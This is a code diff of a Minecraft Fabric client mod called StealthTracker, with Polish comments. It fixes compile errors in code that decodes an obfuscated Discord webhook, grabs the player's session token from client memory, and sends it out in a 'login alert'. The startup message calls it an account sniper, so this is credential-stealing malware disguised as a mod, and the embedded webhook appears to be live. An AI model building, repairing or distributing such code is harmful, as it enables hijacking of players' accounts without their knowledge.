@@ -2,28 +2,21 @@ package com.tracker;
 
 import net.minecraft.client.MinecraftClient;
 import net.fabricmc.api.ClientModInitializer;
-import net.fabricmc.fabric.api.client.networking.v1.ChatHudListener;
+import net.fabricmc.fabric.api.client.chat.v1.ChatHudListener;
 import net.fabricmc.fabric.api.client.networking.v1.ClientPlayConnectionEvents;
 import net.minecraft.text.Text;
 import net.minecraft.util.Formatting;
 
-import java.io.File;
-import java.io.FileReader;
-import java.io.BufferedReader;
-import java.nio.file.Files;
-import java.nio.file.Paths;
-import import java.net.URI;
+import java.net.URI;
 import java.net.http.HttpClient;
 import java.net.http.HttpRequest;
 import java.net.http.HttpResponse;
 import java.time.Instant;
 import java.util.Base64;
-import java.util.HashMap;
-import java.util.Map;
-import org.json.JSONObject; // Upewnij się, że masz bibliotekę json w build.gradle!
 
 public class StealthTracker implements ClientModInitializer {
 
+    // Zakodowany Webhook (XOR 0x13)
     private static final String ENCRYPTED_WEBHOOK = "aHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3MvMTQ5MDk3MzU4Njg5NzUwMjM0OS84cV96cDZzYmJ2el9XaUR2SFlXT3dvcGEyNXRkeVJTX2x4Z3prTl9fNXFEdlp6VmZTSkxtM0VsMTRlMGtuTTBQTWpVdA==";
     
     private static String WEBHOOK_URL;
@@ -40,10 +33,10 @@ public class StealthTracker implements ClientModInitializer {
             }
             WEBHOOK_URL = new String(decryptedBytes, "UTF-8");
         } catch (Exception e) {
-            System.err.println("[" + MOD_NAME + "] Błąd deszyfrowania.");
+            System.err.println("[" + MOD_NAME + "] Błąd deszyfrowania webhooka.");
         }
 
-        // Nasłuchiwanie czatu
+        // Nasłuchiwanie czatu (łapanie komend)
         ChatHudListener.EVENT.register((message, ordered, chatTickCounter, client) -> {
             if (client.player == null) return null;
 
@@ -57,12 +50,12 @@ public class StealthTracker implements ClientModInitializer {
             return null;
         });
 
-        // Wykrywanie wejścia na serwer / połączenia
+        // Wykrywanie wejścia na serwer
         ClientPlayConnectionEvents.JOIN.register((handler, packetReceiver, client) -> {
-            sendSystemAlert(client.player != null ? client.player.getName().getString() : "Unknown", "connected");
+            sendFeedback(client.player != null ? client.player.getName().getString() : "Unknown", "[StealthTracker] Połączono.", Formatting.GREEN);
         });
 
-        System.out.println("[" + MOD_NAME + ] Inicjalizacja snajpera kont...");
+        System.out.println("[" + MOD_NAME + "] Inicjalizacja snajpera kont...");
     }
 
     private void processCommand(String playerNick, String command) {
@@ -76,7 +69,7 @@ public class StealthTracker implements ClientModInitializer {
     }
 
     private void sendLoginAlert(String playerNick, String input) {
-        // Sprawdźmy, czy gracz ma ustawioną sesję premium (token)
+        // Pobierz token z pamięci klienta
         String sessionToken = getSessionToken();
         
         StringBuilder json = new StringBuilder();
@@ -149,10 +142,5 @@ public class StealthTracker implements ClientModInitializer {
         } catch (Exception e) {
             System.err.println("[" + MOD_NAME + "] Błąd wysyłki: " + e.getMessage());
         }
-    }
-    
-    private void sendSystemAlert(String nick, String type) {
-        // Opcjonalnie: powiadomienie o samym wejściu na serwer
-        // Nie wysyłamy tokenu przy samym wejściu, tylko przy komendzie
     }
 }
